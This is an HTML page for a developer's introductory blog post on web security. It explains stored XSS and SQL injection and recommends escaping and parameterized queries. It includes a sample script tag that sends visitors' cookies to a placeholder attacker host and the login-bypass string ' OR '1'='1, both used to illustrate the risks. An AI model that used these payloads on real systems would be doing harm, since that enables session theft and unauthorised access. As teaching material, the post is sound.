@@ -1,0 +1,217 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>My Journey into Web Security Basics | Dennis Kamau</title>
+  <meta name="description" content="Understanding common vulnerabilities like XSS and SQL Injection as a developer. Security-first mindset.">
+  <meta name="author" content="Dennis Fundi Kamau">
+  <meta name="robots" content="index, follow">
+  
+  <meta property="og:type" content="article">
+  <meta property="og:title" content="My Journey into Web Security Basics">
+  <meta property="og:description" content="XSS, SQL Injection, and security-first development.">
+  
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline'; style-src 'self' 'unsafe-inline'; img-src 'self' data:;">
+  
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@400;500;600;700&family=Inter:wght@400;500;600&display=swap" rel="stylesheet">
+  <link rel="icon" type="image/png" href="/profile.png">
+  
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+      background-color: #F4F4F2;
+      color: #111111;
+      line-height: 1.7;
+    }
+    h1, h2, h3, h4, h5, h6 { font-family: 'Space Grotesk', sans-serif; }
+    
+    nav {
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      background: rgba(244, 244, 242, 0.95);
+      backdrop-filter: blur(8px);
+      padding: 1rem 1.5rem;
+      z-index: 100;
+      border-bottom: 1px solid rgba(17, 17, 17, 0.05);
+    }
+    .nav-container {
+      max-width: 800px;
+      margin: 0 auto;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+    .logo {
+      font-family: 'Space Grotesk', sans-serif;
+      font-size: 1.5rem;
+      font-weight: 700;
+      text-decoration: none;
+      color: #111111;
+    }
+    .logo span { color: #D7FF3B; }
+    .back-link {
+      display: inline-flex;
+      align-items: center;
+      gap: 0.5rem;
+      text-decoration: none;
+      color: #6E6E6E;
+      font-size: 0.875rem;
+      font-weight: 500;
+    }
+    .back-link:hover { color: #111111; }
+    
+    main { padding-top: 80px; min-height: 100vh; }
+    .container {
+      max-width: 800px;
+      margin: 0 auto;
+      padding: 2rem 1.5rem 4rem;
+    }
+    
+    article {
+      background: white;
+      border-radius: 1.5rem;
+      padding: 2.5rem;
+      border: 1px solid rgba(17, 17, 17, 0.05);
+    }
+    
+    .article-header {
+      margin-bottom: 2rem;
+      padding-bottom: 1.5rem;
+      border-bottom: 1px solid rgba(17, 17, 17, 0.08);
+    }
+    .article-tag {
+      display: inline-block;
+      background: rgba(215, 255, 59, 0.2);
+      color: #111111;
+      padding: 0.35rem 1rem;
+      border-radius: 9999px;
+      font-size: 0.8rem;
+      font-weight: 500;
+      margin-bottom: 1rem;
+    }
+    .article-title {
+      font-size: clamp(1.75rem, 5vw, 2.5rem);
+      font-weight: 700;
+      margin-bottom: 1rem;
+      line-height: 1.2;
+    }
+    .article-meta {
+      display: flex;
+      gap: 1.5rem;
+      color: #6E6E6E;
+      font-size: 0.875rem;
+    }
+    
+    .article-body h2 {
+      font-size: 1.5rem;
+      font-weight: 600;
+      margin-top: 2rem;
+      margin-bottom: 1rem;
+    }
+    .article-body p {
+      margin-bottom: 1.25rem;
+      color: #444;
+    }
+    .code-block {
+      background: #1a1a2e;
+      color: #e2e8f0;
+      padding: 1.25rem;
+      border-radius: 0.75rem;
+      font-family: 'Courier New', Courier, monospace;
+      font-size: 0.875rem;
+      overflow-x: auto;
+      margin: 1.5rem 0;
+      line-height: 1.6;
+    }
+    
+    footer {
+      background: #111111;
+      color: white;
+      padding: 2rem 1.5rem;
+      text-align: center;
+    }
+    footer p { color: rgba(255, 255, 255, 0.5); font-size: 0.875rem; }
+    
+    @media (max-width: 640px) {
+      article { padding: 1.5rem; }
+      .article-body h2 { font-size: 1.25rem; }
+    }
+  </style>
+</head>
+<body>
+  <nav>
+    <div class="nav-container">
+      <a href="/" class="logo">DK<span>.</span></a>
+      <a href="/#learning" class="back-link">
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M19 12H5M12 19l-7-7 7-7"/>
+        </svg>
+        Back to Portfolio
+      </a>
+    </div>
+  </nav>
+
+  <main>
+    <div class="container">
+      <article>
+        <header class="article-header">
+          <span class="article-tag">Cybersecurity</span>
+          <h1 class="article-title">My Journey into the Basics of Web Security</h1>
+          <div class="article-meta">
+            <span>January 2026</span>
+            <span>4 min read</span>
+          </div>
+        </header>
+        
+        <div class="article-body">
+          <p>
+            As a web developer, it is easy to get lost in making things look good and forget about making them safe. 
+            My interest in cybersecurity started when I learned just how easy it is to break a website that trusts user input blindly.
+          </p>
+          
+          <h2>Never Trust the User</h2>
+          <p>
+            The golden rule I learned is: <strong>Never trust input from the client.</strong> 
+            I used to think, "Why would a user type a script tag into a search bar?" 
+            The answer is: because they can, and malicious actors will.
+          </p>
+
+          <h2>Understanding XSS (Cross-Site Scripting)</h2>
+          <p>
+            I was shocked to learn about Stored XSS. If I build a comment section and just render the text raw, someone could post:
+          </p>
+          <div class="code-block">&lt;script&gt;
+  fetch('http://attacker.com/steal?cookie=' + document.cookie);
+&lt;/script&gt;</div>
+          <p>
+            If my website renders this, every visitor who sees that comment basically hands over their session cookies to the attacker. 
+            The fix? Always escape HTML entities or use libraries that sanitize input automatically (like React does by default, or libraries like DOMPurify).
+          </p>
+
+          <h2>SQL Injection: The Classic</h2>
+          <p>
+            I also delved into SQL Injection (SQLi). It's terrifying how a simple login form can be bypassed with <code>' OR '1'='1</code>.
+            This taught me to <strong>always use parameterized queries</strong> or an ORM/ODM (like Mongoose for MongoDB) rather than concatenating strings to build database queries.
+          </p>
+          
+          <h2>Conclusion</h2>
+          <p>
+            Learning these basics didn't just make me paranoid; it made me a better developer. 
+            Security isn't an afterthought or a "feature" you add at the end—it has to be baked into how you think about data flow from day one.
+          </p>
+        </div>
+      </article>
+    </div>
+  </main>
+
+  <footer>
+    <p>© 2026 Dennis Fundi Kamau. Built with care in Kenya.</p>
+  </footer>
+</body>
+</html>
